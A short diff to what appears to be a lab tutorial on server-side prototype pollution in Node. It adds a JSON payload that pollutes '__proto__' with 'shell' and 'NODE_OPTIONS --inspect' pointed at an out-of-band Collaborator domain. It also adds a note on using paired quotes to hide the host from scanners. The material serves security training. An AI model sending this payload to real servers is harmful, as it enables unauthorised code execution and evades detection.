@@ -258,10 +258,12 @@ Then **activate the function** that creates the process. To find it without know
 {
   "__proto__": {
     "shell": "node",
-    "NODE_OPTIONS": "--inspect=COLLABORATOR\"\".example\"\".com"
+    "NODE_OPTIONS": "--inspect=ID\"\".oastify\"\".com"
   }
 }
 ```
+
+Here `ID.oastify.com` is your Collaborator domain. Node removes the paired quotes, so the lookup goes to the real domain, while tools that only extract host names from text do not trigger it.
 
 Lab: Remote code execution via server-side prototype pollution (Practitioner)
 
